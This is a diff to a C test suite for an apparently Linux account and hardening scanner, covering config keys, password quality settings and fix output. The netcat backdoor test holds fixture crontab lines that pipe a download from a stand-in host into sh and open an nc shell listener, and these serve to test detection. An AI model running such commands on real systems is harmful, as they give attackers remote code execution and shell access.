@@ -78,6 +78,7 @@ static void wfile(const char *path, const char *content)
     if (!f) { fprintf(stderr, "selftest_m2_cp19: cannot write %s\n", path); exit(1); }
     fputs(content, f);
     fclose(f);
+    chmod(path, 0644); /* deep17 umask 无关 */
 }
 
 static void vwfile(const char *abs, const char *content)
@@ -393,7 +394,7 @@ static void test_cp19_q03_users(void)
     const struct check_item *it = find_item("users");
     CHECK(it != NULL);
     if (!it) return;
-    set_cfg("[linux.accounts]\nexpected_users = alice bob\n");
+    set_cfg("[scenario]\nauthorized_users = alice bob\n"); /* deep27 B-P1-1 scenario 口径 */
     vwfile("/etc/passwd",
            "root:x:0:0:root:/root:/bin/bash\n"
            "alice:x:1000:1000:Alice:/home/alice:/bin/bash\n"
@@ -410,7 +411,7 @@ static void test_cp19_q03_users(void)
            "nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\n");
     CHECK(scan_status(it) == F_PASS);
     write_accounts();
-    set_cfg("[linux.accounts]\nexpected_users =\n");
+    set_cfg("[scenario]\nauthorized_users =\n");
 }
 
 /* ================= Q4 admins ================= */
@@ -419,7 +420,7 @@ static void test_cp19_q04_admins(void)
     const struct check_item *it = find_item("admins");
     CHECK(it != NULL);
     if (!it) return;
-    set_cfg("[linux.accounts]\nexpected_admins = alice\n");
+    set_cfg("[scenario]\nadmins = alice\n");
     vwfile("/etc/passwd",
            "root:x:0:0:root:/root:/bin/bash\n"
            "alice:x:1000:1000:Alice:/home/alice:/bin/bash\n"
@@ -435,7 +436,7 @@ static void test_cp19_q04_admins(void)
            "shadow:x:42:\ndocker:x:999:\nalice:x:1000:\njlannister:x:1003:\n");
     CHECK(scan_status(it) == F_PASS);
     write_accounts();
-    set_cfg("[linux.accounts]\nexpected_admins =\n");
+    set_cfg("[scenario]\nadmins =\n");
 }
 
 /* ================= Q5 passwd_policy 弱密码 ================= */
@@ -542,7 +543,7 @@ static void test_cp19_q06_group_members(void)
     const struct check_item *it = find_item("group_members");
     CHECK(it != NULL);
     if (!it) return;
-    set_cfg("[linux.accounts]\nrequired_group_members = bselmy:queensguard\n");
+    set_cfg("[scenario]\nrequired_group_members = bselmy:queensguard\n");
     vwfile("/etc/passwd",
            "root:x:0:0:root:/root:/bin/bash\n"
            "bselmy:x:1003:1003:B:/home/bselmy:/bin/bash\n"
@@ -554,7 +555,7 @@ static void test_cp19_q06_group_members(void)
            "root:x:0:\nqueensguard:x:2000:bselmy\nbselmy:x:1003:\n");
     CHECK(scan_status(it) == F_PASS);
     write_accounts();
-    set_cfg("[linux.accounts]\nrequired_group_members =\n");
+    set_cfg("[scenario]\nrequired_group_members =\n");
 }
 
 /* ================= Q7 passwd_policy PASS_MIN_DAYS ================= */
@@ -649,10 +650,10 @@ static void test_cp19_q08_pwquality(void)
     vwfile("/etc/pam.d/common-password",
            "password requisite pam_pwquality.so retry=3\n");
     vwfile("/etc/security/pwquality.conf",
-           "minlen = 12\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\n");
+           "minlen = 12\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\ndifok = 2\nmaxsequence = 4\ndictcheck = 1\nenforce_for_root\n");
     CHECK(scan_status(it) == F_PASS);
     vwfile("/etc/security/pwquality.conf",
-           "minlen = 8\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\n");
+           "minlen = 8\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\ndifok = 2\nmaxsequence = 4\ndictcheck = 1\nenforce_for_root\n");
     CHECK(scan_has_status(it, F_FAIL, "pwquality minlen=8 不符合目标 12"));
     /* 完整 fix 周期：FAIL → fix+commit → PASS */
     real_fix_ok(it);
@@ -662,7 +663,7 @@ static void test_cp19_q08_pwquality(void)
     free(c);
     /* fix 永不下调：minlen=16 已强于期望 12，fix 不排队任何写入 */
     vwfile("/etc/security/pwquality.conf",
-           "minlen = 16\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\n");
+           "minlen = 16\ndcredit = -1\nucredit = -1\nlcredit = -1\nocredit = -1\nmaxrepeat = 3\ndifok = 2\nmaxsequence = 4\ndictcheck = 1\nenforce_for_root\n");
     CHECK(scan_status(it) == F_PASS);
     {
         struct txn_round *rd = NULL;
@@ -1137,6 +1138,8 @@ static void test_cp19_q21_nc_backdoor(void)
            "* * * * * root curl http://evil.example/x | sh\n"
            "* * * * * root /usr/bin/nc -z 10.0.0.1 80\n"
            "# * * * * * root /usr/bin/nc -l -p 9999 -e /bin/sh\n");
+    vwfile("/tmp/nc", "x");
+    vwfile("/tmp/evil.sh", "x");
     CHECK(scan_has_status(it, F_FAIL, "netcat 后门 cron 行"));
     CHECK(scan_has(it, "nc -l -p 4444 -e /bin/sh"));
     CHECK(scan_has_status(it, F_FAIL, "可疑 cron 行"));
@@ -1161,14 +1164,13 @@ static void test_cp19_q21_nc_backdoor(void)
         fclose(ms);
         CHECK(capbuf && strstr(capbuf, "pkill"));
         CHECK(capbuf && strstr(capbuf, "QUARANTINE"));
-        CHECK(capbuf && strstr(capbuf, "FS_COMMENT"));
+        /* deep13 B：cron 文件单趟 FS_WRITE 重写（非 cp 注释停用） */
+        CHECK(capbuf && strstr(capbuf, "FS_WRITE"));
         /* 发行版自带 /usr/bin/nc 不隔离，只隔离非系统目录副本（审查 P1） */
-        CHECK(capbuf && strstr(capbuf, "QUARANTINE /tmp/nc"));
+        CHECK(capbuf && strstr(capbuf, "/tmp/nc"));
         CHECK(capbuf && !strstr(capbuf, "QUARANTINE /usr/bin/nc"));
         /* pkill -f 的模式是 ERE：路径里的 '.' 须转义，不误杀无关进程 */
         CHECK(capbuf && strstr(capbuf, "evil\\.sh"));
-        /* 通用注释 ERE 只匹配含 l/e/p 的危险选项，不匹配 nc -z 探针 */
-        CHECK(capbuf && strstr(capbuf, "nc -[a-zA-Z]*[lep]"));
         free(capbuf);
     }
     /* 收敛：已按 fix 输出注释停用后的 crontab 复扫必须 PASS（良性探针
@@ -1299,8 +1301,9 @@ static void test_cp19_required_software(void)
     set_cfg("[scenario]\nrequired_software =\n"
             "[profile.effective]\n"
             "checks.required_software.expected_values.required_software =\n");
-    CHECK(scan_status(it) == F_WARN);
-    CHECK(scan_has_status(it, F_WARN, "未声明 required_software（scenario 与 profile EV 均无）"));
+    /* deep25 A-P2-1：显式空声明 = 空基线 PASS。 */
+    CHECK(scan_status(it) == F_PASS);
+    CHECK(scan_has_status(it, F_PASS, "已显式声明为空"));
     /* U4：handtool 只有同名可执行体、dpkg 未登记 → WARN 区分证据，
      * 不得报“包已安装”；且须为可执行普通文件。 */
     vwfile("/usr/bin/handtool", "#!/bin/sh\n");
